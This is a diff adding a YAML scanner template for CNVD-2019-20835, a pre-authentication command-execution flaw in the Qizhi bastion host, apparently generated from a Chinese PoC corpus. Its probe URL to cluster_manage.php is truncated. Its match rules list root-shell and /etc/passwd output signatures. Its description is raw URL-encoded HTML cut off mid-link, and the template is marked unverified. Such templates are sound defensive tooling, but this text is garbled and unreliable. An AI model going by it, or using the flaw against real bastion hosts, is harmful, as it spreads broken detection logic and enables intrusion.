@@ -1,0 +1,78 @@
+Id:
+VulnIde: 'vuln-Tss-3544'
+Name: 'CNVD-2019-20835）齐治堡垒机 前台远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/listener/cluster_manage.php?n=1&a=['
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CNVD-2019-20835）齐治堡垒机 前台远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="0efe2b6647f7bc1bafd888f7834b77b0" id="1egVA"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="1e01be0e66df20476e1eef7f719bb0ac"%3E利用条件：无需登录%3C/p%3E%3Ch2 data-lake-id="5b55645c6fc73b8c9ac0327efeda837f" id="PSv06"%3E二、漏洞影响%3C/h2%3E%3Ch2 data-lake-id="bf20deb71727ead788a6d7b93b9c4dd6" id="26ZEO"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="1bd8851d3ed12c27f43e1a41cf618e41" id="MA7Tt"%3E漏洞分析%3C/h3%3E%3Cp data-lake-id="04b3f9e86b90497585be985cf78d2526"%3E问题出现在ha_request.php文件，第37行的exec函数，\$url为用户可控的变量，可见第33和34行。目光来到第23和24行，只要node_request函数的返回值为"OK"，即可跳过fatal函数（此函数为自定义函数，作用类似PHP内置的exit函数），继续往下执行。%3C/p%3E%3Ch1 data-lake-id="34e7163fd2c728f74d40f35c3853ab3e" id="FNL55"%3E　　Node_request函数的定义在include/common.php文件中，见下图2。按照其原本的逻辑，其作用是请求\$url，并返回其内容。根据代码逻辑，\$url%3C/h1%3E%3Cp data-lake-id="ebe4597e09179a68b6c001c0b48ba471"%3E\"http://\$req_ipaddr\".\"/listener/\$method.phpn=\$req_node_id&a=\".urlencode(json_encode(\$args));。所以\$url变量值类似于%3C/p%3E%3Cp data-lake-id="3e91529920abee9236f9088e493a5ec5"%3E%3Ca href="http://10.20.10.11/listener/cluster_
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-1062）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=101062
+  https://www.cnblogs.com/StudyCat/p/11256944.html
+  https://www.cnblogs.com/StudyCat/p/11256944.html%3C/a%3E%3C/p%3E%3C/blockquote%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CNVD-2019-20835）齐治堡垒机 前台远程命令执行漏洞
+    Description: |
+      【语料描述】CNVD-2019-20835）齐治堡垒机 前台远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="0efe2b6647f7bc1bafd888f7834b77b0" id="1egVA"%3E一、漏洞简介%3C/h2%3E%3Cp data-lake-id="1e01be0e66df20476e1eef7f719bb0ac"%3E利用条件：无需登录%3C/p%3E%3Ch2 data-lake-id="5b55645c6fc73b8c9ac0327efeda837f" id="PSv06"%3E二、漏洞影响%3C/h2%3E%3Ch2 data-lake-id="bf20deb71727ead788a6d7b93b9c4dd6" id="26ZEO"%3E三、复现过程%3C/h2%3E%3Ch3 data-lake-id="1bd8851d3ed12c27f43e1a41cf618e41" id="MA7Tt"%3E漏洞分析%3C/h3%3E%3Cp data-lake-id="04b3f9e86b90497585be985cf78d2526"%3E问题出现在ha_request.php文件，第37行的exec函数，\$url为用户可控的变量，可见第33和34行。目光来到第23和24行，只要node_request函数的返回值为"OK"，即可跳过fatal函数（此函数为自定义函数，作用类似PHP内置的exit函数），继续往下执行。%3C/p%3E%3Ch1 data-lake-id="34e7163fd2c728f74d40f35c3853ab3e" id="FNL55"%3E　　Node_request函数的定义在include/common.php文件中，见下图2。按照其原本的逻辑，其作用是请求\$url，并返回其内容。根据代码逻辑，\$url%3C/h1%3E%3Cp data-lake-id="ebe4597e09179a68b6c001c0b48ba471"%3E\"http://\$req_ipaddr\".\"/listener/\$method.phpn=\$req_node_id&a=\".urlencode(json_encode(\$args));。所以\$url变量值类似于%3C/p%3E%3Cp data-lake-id="3e91529920abee9236f9088e493a5ec5"%3E%3Ca href="http://10.20.10.11/listener/cluster_
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-1062）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-1062)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-1062). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
